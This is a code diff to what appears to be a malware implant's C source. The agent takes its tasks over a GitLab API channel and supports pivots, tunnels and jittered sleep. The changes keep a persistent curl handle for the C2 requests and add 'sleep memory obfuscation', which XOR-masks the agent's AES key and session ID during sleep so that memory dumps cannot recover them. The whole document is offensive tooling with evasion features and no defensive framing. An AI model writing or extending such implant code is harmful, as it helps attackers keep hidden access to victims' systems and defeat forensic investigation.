@@ -92,6 +92,10 @@ extern int nax_build_result(uint32_t task_id, uint8_t status,
 extern int nax_build_heartbeat(uint8_t *out, uint32_t *out_len);
 extern int nax_build_no_tasks(uint8_t *out, uint32_t *out_len);
 
+/* ===== persistent curl handle — same fix as https.c to avoid
+ *       thread churn from curl_easy_init()/cleanup() per request ===== */
+static CURL *g_curl_persistent = NULL;
+
 static void ping_pivot(NaxAgent *a, NaxPivot *p)
 {
     uint8_t  frame[NAX_FRAME_HDR + 16];
@@ -288,8 +292,11 @@ static int gitlab_api(const char *method, const char *api_path,
     char url[2048];
     snprintf(url, sizeof(url), "%s/api/v4%s", _gl_url, api_path);
 
-    CURL *curl = curl_easy_init();
-    if (!curl) return -1;
+    if (!g_curl_persistent)
+        g_curl_persistent = curl_easy_init();
+    if (!g_curl_persistent) return -1;
+    curl_easy_reset(g_curl_persistent);
+    CURL *curl = g_curl_persistent;
 
     struct curl_slist *headers = NULL;
     char auth_hdr[256];
@@ -320,12 +327,15 @@ static int gitlab_api(const char *method, const char *api_path,
         curl_easy_getinfo(curl, CURLINFO_RESPONSE_CODE, &status);
 
     curl_slist_free_all(headers);
-    curl_easy_cleanup(curl);
 
     if (rc != CURLE_OK) {
+        /* Connection failed — destroy handle so next call gets a clean one */
+        curl_easy_cleanup(curl);
+        g_curl_persistent = NULL;
         free(buf.data);
         return -1;
     }
+    /* Handle stays alive — reused on next call */
 
     if (resp_out)     *resp_out     = buf.data;
     if (resp_len_out) *resp_len_out = buf.size;
@@ -710,7 +720,120 @@ void nax_gitlab_main(NaxAgent *a)
         while (a->running) {
             if (!a->tunnel_head) {
                 uint32_t slp = effective_sleep_ms(a);
-                if (slp > 0) sleep_ms(slp);
+                if (slp > 0) {
+                    DBG("sleeping %u ms (configured=%u jitter=%u%%)",
+                        slp, a->cfg.sleep_ms, a->cfg.jitter_pct);
+
+                    /* Sleep memory obfuscation
+                     * XOR sensitive fields (aes_key, session_uid) with an
+                     * ephemeral key from /dev/urandom.  The key is stored
+                     * scrambled in a static buffer during nanosleep so a
+                     * memory dump cannot recover plaintext secrets.
+                     * Zero syscalls for key storage. */
+
+                    #ifndef NAX_OBF_KEY_LEN
+                    #define NAX_OBF_KEY_LEN 64u
+                    #endif
+
+                    static uint8_t  g_obf_store[NAX_OBF_KEY_LEN];
+                    static uint64_t g_obf_scramble;
+
+                    uint8_t obf_key[NAX_OBF_KEY_LEN];
+                    int obf_ok = 0;
+
+                    FILE *uf = fopen("/dev/urandom", "rb");
+                    if (uf) {
+                        fread(obf_key, 1, NAX_OBF_KEY_LEN, uf);
+                        fclose(uf);
+                        obf_ok = 1;
+
+#ifdef NAX_DEBUG
+                        {
+                            char hex[NAX_AES_KEY_SIZE * 2 + 1];
+                            for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
+                                snprintf(hex + i*2, 3, "%02x", a->cfg.aes_key[i]);
+                            DBG("[obf-encrypt] aes_key before: %s", hex);
+                        }
+#endif
+
+                        /* XOR aes_key */
+                        volatile uint8_t *kp = (volatile uint8_t *)a->cfg.aes_key;
+                        for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
+                            kp[i] ^= obf_key[i % NAX_OBF_KEY_LEN];
+
+                        /* XOR session_uid (16 bytes binary) */
+                        volatile uint8_t *up = (volatile uint8_t *)session_uid;
+                        for (uint32_t i = 0; i < 16; i++)
+                            up[i] ^= obf_key[(NAX_AES_KEY_SIZE + i) % NAX_OBF_KEY_LEN];
+
+#ifdef NAX_DEBUG
+                        {
+                            char hex[NAX_AES_KEY_SIZE * 2 + 1];
+                            for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
+                                snprintf(hex + i*2, 3, "%02x", a->cfg.aes_key[i]);
+                            DBG("[obf-encrypt] aes_key after (obfuscated): %s", hex);
+                        }
+#endif
+
+                        /* Store obf key scrambled in static buffer */
+                        {
+                            volatile uint8_t stack_canary;
+                            g_obf_scramble = (uint64_t)(uintptr_t)&stack_canary
+                                           ^ ((uint64_t)time(NULL) * 6364136223846793005ULL + 1);
+                            uint8_t *sc = (uint8_t *)&g_obf_scramble;
+                            for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++)
+                                g_obf_store[i] = obf_key[i] ^ sc[i % sizeof(g_obf_scramble)];
+                        }
+
+                        /* Zero plaintext key on stack */
+                        volatile uint8_t *zp = (volatile uint8_t *)obf_key;
+                        for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++) zp[i] = 0;
+                    }
+
+                    sleep_ms(slp);
+
+                    if (obf_ok) {
+                        /* Recover obf key from scrambled store */
+                        uint8_t restore_key[NAX_OBF_KEY_LEN];
+                        {
+                            uint8_t *sc = (uint8_t *)&g_obf_scramble;
+                            for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++)
+                                restore_key[i] = g_obf_store[i] ^ sc[i % sizeof(g_obf_scramble)];
+                        }
+
+                        /* Wipe store and scramble immediately */
+                        {
+                            volatile uint8_t *zs = (volatile uint8_t *)g_obf_store;
+                            for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++) zs[i] = 0;
+                            volatile uint64_t *zq = (volatile uint64_t *)&g_obf_scramble;
+                            *zq = 0;
+                        }
+
+                        /* Restore aes_key */
+                        volatile uint8_t *kp = (volatile uint8_t *)a->cfg.aes_key;
+                        for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
+                            kp[i] ^= restore_key[i % NAX_OBF_KEY_LEN];
+
+                        /* Restore session_uid */
+                        volatile uint8_t *up = (volatile uint8_t *)session_uid;
+                        for (uint32_t i = 0; i < 16; i++)
+                            up[i] ^= restore_key[(NAX_AES_KEY_SIZE + i) % NAX_OBF_KEY_LEN];
+
+#ifdef NAX_DEBUG
+                        {
+                            char hex[NAX_AES_KEY_SIZE * 2 + 1];
+                            for (uint32_t i = 0; i < NAX_AES_KEY_SIZE; i++)
+                                snprintf(hex + i*2, 3, "%02x", a->cfg.aes_key[i]);
+                            DBG("[obf-decrypt] aes_key after restore: %s", hex);
+                        }
+#endif
+
+                        /* Zero restore key */
+                        volatile uint8_t *zp = (volatile uint8_t *)restore_key;
+                        for (uint32_t i = 0; i < NAX_OBF_KEY_LEN; i++) zp[i] = 0;
+                    }
+                    DBG("sleep done");
+                }
             }
 
             nax_opsec_heartbeat();
@@ -927,6 +1050,10 @@ void nax_gitlab_main(NaxAgent *a)
         }
     }
 
+    if (g_curl_persistent) {
+        curl_easy_cleanup(g_curl_persistent);
+        g_curl_persistent = NULL;
+    }
     curl_global_cleanup();
 }
 
